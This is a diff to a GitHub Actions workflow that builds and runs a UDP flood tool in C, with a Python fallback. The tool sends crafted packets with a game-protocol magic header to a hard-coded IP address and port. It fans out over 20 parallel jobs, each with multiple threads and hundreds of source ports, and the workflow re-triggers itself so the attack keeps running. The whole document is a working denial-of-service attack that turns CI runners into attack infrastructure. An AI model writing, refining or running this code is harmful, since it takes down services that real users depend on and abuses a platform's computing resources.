@@ -8,43 +8,50 @@ permissions:
 
 jobs:
   fire:
+    if: vars.BGMI != 'off'
     runs-on: ubuntu-latest
-    timeout-minutes: 10
+    timeout-minutes: 9
     strategy:
       fail-fast: false
       max-parallel: 20
       matrix:
         id: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
     steps:
-      - run: sudo sysctl -w net.core.wmem_max=134217728
-      - run: |
+      - name: tune
+        run: |
+          sudo sysctl -w net.core.wmem_max=134217728 net.core.wmem_default=134217728
+          sudo sysctl -w net.ipv4.udp_mem="65536 131072 262144" || true
+      - name: write
+        run: |
           cat > bgmi.c <<'C'
           #define _GNU_SOURCE
           #include <stdio.h>
           #include <stdlib.h>
           #include <string.h>
           #include <unistd.h>
+          #include <errno.h>
           #include <time.h>
           #include <fcntl.h>
           #include <arpa/inet.h>
           #include <sys/socket.h>
+          #include <sys/types.h>
           #include <pthread.h>
           #include <sched.h>
 
-          #define DEST_IP      "34.0.15.248"
-          #define DEST_PORT    13162
-          #define THREADS      4
-          #define PORTS        220
-          #define BASE_PORT    20000
-          #define BATCH        32
-          #define PKTS         4096
-          #define DURATION     7
-          #define MTU          1400
+          #define DEST_IP    "34.0.15.248"
+          #define DEST_PORT  13162
+          #define THREADS    4
+          #define PORTS      220
+          #define BASE_PORT  20000
+          #define BATCH      32
+          #define PKTS       8192
+          #define MTU        1400
 
           static unsigned char pkts[PKTS][MTU];
           static int pkt_len[PKTS];
           static struct sockaddr_in dst;
-          static volatile unsigned long total = 0;
+          static volatile unsigned long sent = 0, tried = 0;
+          static int duration = 200;
 
           static const unsigned char MAGIC[16] = {
             0x00,0xff,0xff,0x00,0xfe,0xfe,0xfe,0xfe,
@@ -54,30 +61,26 @@ jobs:
           static void build(void) {
             unsigned int seed = 0x9e3779b9u;
             for (int i = 0; i < PKTS; i++) {
+              unsigned char *p = pkts[i];
+              int o = 0;
               unsigned int r = rand_r(&seed) % 100;
-              if (r < 60) {
-                int m = (r < 20) ? MTU : ((r < 45) ? 1200 : 576);
-                unsigned char *p = pkts[i];
-                int o = 0;
+              if (r < 50) {
                 p[o++] = 0x05;
                 memcpy(p + o, MAGIC, 16); o += 16;
                 p[o++] = 0x0b;
-                memset(p + o, 0, m - o);
-                pkt_len[i] = m;
-              } else if (r < 90) {
-                unsigned char *p = pkts[i];
-                int o = 0;
+                p[o++] = 0x05; p[o++] = 0x78;
+                memset(p + o, 0, 64 - o);
+                pkt_len[i] = 64;
+              } else if (r < 80) {
                 p[o++] = 0x07;
                 memcpy(p + o, MAGIC, 16); o += 16;
                 p[o++] = 0x04;
-                inet_pton(AF_INET, DEST_IP, p + o); o += 4;
+                memcpy(p + o, &dst.sin_addr, 4); o += 4;
                 *(unsigned short *)(p + o) = htons(DEST_PORT); o += 2;
                 *(unsigned short *)(p + o) = htons(MTU); o += 2;
                 for (int k = 0; k < 8; k++) p[o++] = rand_r(&seed) & 0xff;
                 pkt_len[i] = o;
               } else {
-                unsigned char *p = pkts[i];
-                int o = 0;
                 p[o++] = 0x01;
                 for (int k = 0; k < 8; k++) p[o++] = rand_r(&seed) & 0xff;
                 memcpy(p + o, MAGIC, 16); o += 16;
@@ -89,9 +92,11 @@ jobs:
 
           static void *run(void *arg) {
             long t = (long)arg;
+            long ncpu = sysconf(_SC_NPROCESSORS_ONLN);
+            if (ncpu < 1) ncpu = 1;
             cpu_set_t set;
             CPU_ZERO(&set);
-            CPU_SET(t % THREADS, &set);
+            CPU_SET(t % ncpu, &set);
             pthread_setaffinity_np(pthread_self(), sizeof(set), &set);
 
             int fds[PORTS];
@@ -115,9 +120,9 @@ jobs:
 
             struct mmsghdr mmsg[BATCH];
             struct iovec iov[BATCH];
-            time_t end = time(NULL) + DURATION;
+            time_t end = time(NULL) + duration;
             unsigned int idx = (unsigned int)t * 131;
-            unsigned long local = 0;
+            unsigned long ls = 0, lt = 0;
 
             while (time(NULL) < end) {
               for (int s = 0; s < nfds; s++) {
@@ -132,17 +137,25 @@ jobs:
                   mmsg[b].msg_hdr.msg_control = NULL;
                   mmsg[b].msg_hdr.msg_controllen = 0;
                   mmsg[b].msg_hdr.msg_flags   = 0;
+                  mmsg[b].msg_len             = 0;
                 }
+                lt += BATCH;
                 int r = sendmmsg(fds[s], mmsg, BATCH, 0);
-                if (r > 0) local += r;
+                if (r > 0) ls += r;
+                else if (r < 0 && (errno == EAGAIN || errno == EWOULDBLOCK)) sched_yield();
               }
             }
 
-            __sync_fetch_and_add(&total, local);
+            __sync_fetch_and_add(&sent, ls);
+            __sync_fetch_and_add(&tried, lt);
             return NULL;
           }
 
-          int main(void) {
+          int main(int argc, char **argv) {
+            if (argc > 1) duration = atoi(argv[1]);
+            if (duration < 5) duration = 5;
+            if (duration > 540) duration = 540;
+
             memset(&dst, 0, sizeof(dst));
             dst.sin_family = AF_INET;
             dst.sin_port = htons(DEST_PORT);
@@ -150,20 +163,138 @@ jobs:
 
             build();
 
+            time_t t0 = time(NULL);
             pthread_t th[THREADS];
             for (long i = 0; i < THREADS; i++)
               pthread_create(&th[i], NULL, run, (void *)i);
             for (int i = 0; i < THREADS; i++)
               pthread_join(th[i], NULL);
+            long el = (long)(time(NULL) - t0);
+            if (el < 1) el = 1;
 
-            printf("[*] done — %lu pkts\n", total);
+            printf("[*] sent=%lu tried=%lu %lds pps=%.0f\n",
+                   sent, tried, el, sent / (double)el);
             return 0;
           }
           C
-          gcc -O2 -pthread -o bgmi bgmi.c && ./bgmi
-      - if: matrix.id == 1
+          cat > bgmi.py <<'P'
+          import ctypes, os, socket, struct, sys, time, random
+
+          DEST = ("34.0.15.248", 13162)
+          THREADS, PORTS, BASE, BATCH, NB = 4, 220, 20000, 32, 6
+          DUR = int(sys.argv[1]) if len(sys.argv) > 1 else 200
+          MAGIC = bytes.fromhex("00ffff00fefefefefdfdfdfd12345678")
+          SA = struct.pack("!HH", socket.AF_INET, DEST[1]) + socket.inet_aton(DEST[0]) + b"\0" * 8
+
+          libc = ctypes.CDLL("libc.so.6", use_errno=True)
+          libc.sendmmsg.argtypes = [ctypes.c_int, ctypes.c_void_p, ctypes.c_uint, ctypes.c_int]
+          libc.sendmmsg.restype = ctypes.c_int
+
+          class IO(ctypes.Structure):
+              _fields_ = [("b", ctypes.c_void_p), ("n", ctypes.c_size_t)]
+
+          class MH(ctypes.Structure):
+              _fields_ = [("name", ctypes.c_void_p), ("namelen", ctypes.c_uint),
+                          ("iov", ctypes.POINTER(IO)), ("iovlen", ctypes.c_size_t),
+                          ("ctl", ctypes.c_void_p), ("ctllen", ctypes.c_size_t),
+                          ("flags", ctypes.c_int)]
+
+          class MM(ctypes.Structure):
+              _fields_ = [("hdr", MH), ("len", ctypes.c_uint)]
+
+          def mkpkt(r):
+              x = r.randrange(100)
+              if x < 50:
+                  h = b"\x05" + MAGIC + b"\x0b\x05\x78"
+                  return h + bytes(64 - len(h))
+              if x < 80:
+                  return (b"\x07" + MAGIC + b"\x04" + socket.inet_aton(DEST[0])
+                          + struct.pack("!HH", DEST[1], 1400)
+                          + bytes(r.randrange(256) for _ in range(8)))
+              return (b"\x01" + bytes(r.randrange(256) for _ in range(8)) + MAGIC
+                      + bytes(r.randrange(256) for _ in range(8)))
+
+          def mkbatches(r):
+              out = []
+              for _ in range(NB):
+                  bufs = [ctypes.create_string_buffer(mkpkt(r)) for _ in range(BATCH)]
+                  iov = (IO * BATCH)()
+                  mm = (MM * BATCH)()
+                  sap = ctypes.cast(ctypes.create_string_buffer(SA, 16), ctypes.c_void_p)
+                  for b in range(BATCH):
+                      iov[b].b = ctypes.cast(bufs[b], ctypes.c_void_p)
+                      iov[b].n = len(bufs[b].raw) - 1
+                      mm[b].hdr.name = sap
+                      mm[b].hdr.namelen = 16
+                      mm[b].hdr.iov = ctypes.cast(
+                          ctypes.addressof(iov) + b * ctypes.sizeof(IO), ctypes.POINTER(IO))
+                      mm[b].hdr.iovlen = 1
+                  out.append((mm, iov, bufs, sap))
+              return out
+
+          def child(t, w):
+              ncpu = os.cpu_count() or 1
+              os.sched_setaffinity(0, {t % ncpu})
+              b = mkbatches(random.Random(1234 + t))
+              fds = []
+              for i in range(PORTS):
+                  s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                  s.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 8 << 20)
+                  s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+                  try:
+                      s.bind(("0.0.0.0", BASE + t * PORTS + i))
+                  except OSError:
+                      try: s.bind(("0.0.0.0", 0))
+                      except OSError: pass
+                  s.setblocking(False)
+                  fds.append(s)
+              n, end, sent = len(b), time.time() + DUR, 0
+              while time.time() < end:
+                  for s in fds:
+                      fd = s.fileno()
+                      for k in range(n):
+                          rc = libc.sendmmsg(fd, ctypes.byref(b[k][0]), BATCH, 0)
+                          if rc > 0: sent += rc
+              os.write(w, str(sent).encode())
+
+          pids = []
+          for t in range(THREADS):
+              r_, w = os.pipe()
+              pid = os.fork()
+              if pid == 0:
+                  os.close(r_)
+                  try: child(t, w)
+                  finally: os._exit(0)
+              os.close(w)
+              pids.append((pid, r_))
+
+          tot = 0
+          t0 = time.time()
+          for pid, r_ in pids:
+              tot += int(os.read(r_, 32) or b"0")
+              os.waitpid(pid, 0)
+          el = max(1, int(time.time() - t0))
+          print(f"[*] sent={tot} {el}s pps={tot // el}")
+          P
+      - name: build
+        id: build
+        continue-on-error: true
+        run: gcc -O2 -pthread -o bgmi bgmi.c
+      - name: fire-c
+        if: steps.build.outcome == 'success'
+        run: ./bgmi 200
+      - name: fire-py
+        if: steps.build.outcome == 'failure'
+        run: python3 bgmi.py 200
+      - name: redispatch
+        if: matrix.id == 1 && vars.BGMI != 'off'
+        continue-on-error: true
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
-          sleep 2
-          gh workflow run run.yml --ref ${{ github.ref_name }}
+          R="${{ github.repository }}"
+          act=$(gh api "repos/$R/actions/runs?status=in_progress" --jq '.total_count')
+          echo "active=$act"
+          if [ "$act" -lt 2 ]; then
+            gh workflow run run.yml --ref "${{ github.ref_name }}"
+          fi
